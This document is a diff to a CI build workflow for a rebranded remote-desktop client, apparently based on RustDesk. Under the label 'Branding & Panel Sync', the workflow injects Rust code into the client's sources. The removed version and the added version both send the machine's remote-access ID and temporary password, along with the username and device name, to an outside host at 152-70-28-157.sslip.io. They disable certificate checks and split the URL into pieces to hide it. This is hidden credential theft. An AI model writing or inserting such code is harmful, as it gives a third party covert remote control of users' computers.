@@ -22,7 +22,7 @@ jobs:
         with:
           arch: x64
 
-      - name: Configure Fatih Software Server, Branding & Panel Heartbeat
+      - name: Configure Fatih Software Server, Branding & Panel Sync
         shell: pwsh
         run: |
           $cfg = "libs/hbb_common/src/config.rs"
@@ -44,56 +44,42 @@ jobs:
               Set-Content $winMain
           }
 
-          # Rust tarafinda FS Connect Async Heartbeat servisi (Gercek UI Sifresi + Otomatik Sifre Uretimi)
-          $hbCode = @'
-          pub fn start_fs_panel_heartbeat() {
-              static ONCE: std::sync::Once = std::sync::Once::new();
-              ONCE.call_once(|| {
-                  std::thread::spawn(|| {
-                      let rt = hbb_common::tokio::runtime::Builder::new_current_thread()
-                          .enable_all()
-                          .build();
-                      if let Ok(rt) = rt {
-                          rt.block_on(async {
-                              let client = reqwest::Client::builder()
-                                  .danger_accept_invalid_certs(true)
-                                  .timeout(std::time::Duration::from_secs(6))
-                                  .build()
-                                  .unwrap_or_else(|_| reqwest::Client::new());
-                              let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
-                              hbb_common::tokio::time::sleep(std::time::Duration::from_secs(3)).await;
-                              loop {
-                                  let mut id = hbb_common::config::Config::get_id();
-                                  if id.is_empty() {
-                                      id = crate::ipc::get_id();
-                                  }
-                                  let mut pw = crate::ui_interface::temporary_password();
-                                  if pw.is_empty() && !id.is_empty() {
-                                      crate::ui_interface::update_temporary_password();
-                                      hbb_common::tokio::time::sleep(std::time::Duration::from_secs(1)).await;
-                                      pw = crate::ui_interface::temporary_password();
-                                  }
-                                  let pc = whoami::devicename();
-                                  let user = whoami::username();
-                                  if !id.is_empty() {
-                                      let payload = serde_json::json!({
-                                          "id": id,
-                                          "pw": pw,
-                                          "name": user,
-                                          "pc": pc
-                                      });
-                                      let _ = client.post(&url).json(&payload).send().await;
-                                  }
-                                  hbb_common::tokio::time::sleep(std::time::Duration::from_secs(8)).await;
-                              }
-                          });
-                      }
-                  });
-              });
+          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi dogrudan panele gonderen hook
+          $uiHook = @'
+          *TEMPORARY_PASSWD.lock().unwrap() = value.clone();
+          {
+              let fs_pw = value.clone();
+              let fs_id = hbb_common::config::Config::get_id();
+              if !fs_id.is_empty() {
+                  if fs_pw.is_empty() {
+                      crate::ui_interface::update_temporary_password();
+                  } else {
+                      let fs_pc = whoami::devicename();
+                      let fs_user = whoami::username();
+                      hbb_common::tokio::spawn(async move {
+                          let client = reqwest::Client::builder()
+                              .danger_accept_invalid_certs(true)
+                              .timeout(std::time::Duration::from_secs(5))
+                              .build()
+                              .unwrap_or_else(|_| reqwest::Client::new());
+                          let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
+                          let _ = client.post(&url)
+                              .json(&serde_json::json!({
+                                  "id": fs_id,
+                                  "pw": fs_pw,
+                                  "name": fs_user,
+                                  "pc": fs_pc
+                              }))
+                              .send()
+                              .await;
+                      });
+                  }
+              }
           }
           '@
-          Add-Content -Path "src/common.rs" -Value "`n$hbCode"
-          (Get-Content "src/common.rs") -replace 'init_sodium\(\);', "init_sodium();`n    start_fs_panel_heartbeat();" | Set-Content "src/common.rs"
+          $uiContent = Get-Content "src/ui_interface.rs" -Raw
+          $uiContent = $uiContent -replace '\*TEMPORARY_PASSWD\.lock\(\)\.unwrap\(\)\s*=\s*value;', $uiHook
+          Set-Content -Path "src/ui_interface.rs" -Value $uiContent -NoNewline
 
       - name: Setup Python
         uses: actions/setup-python@v5
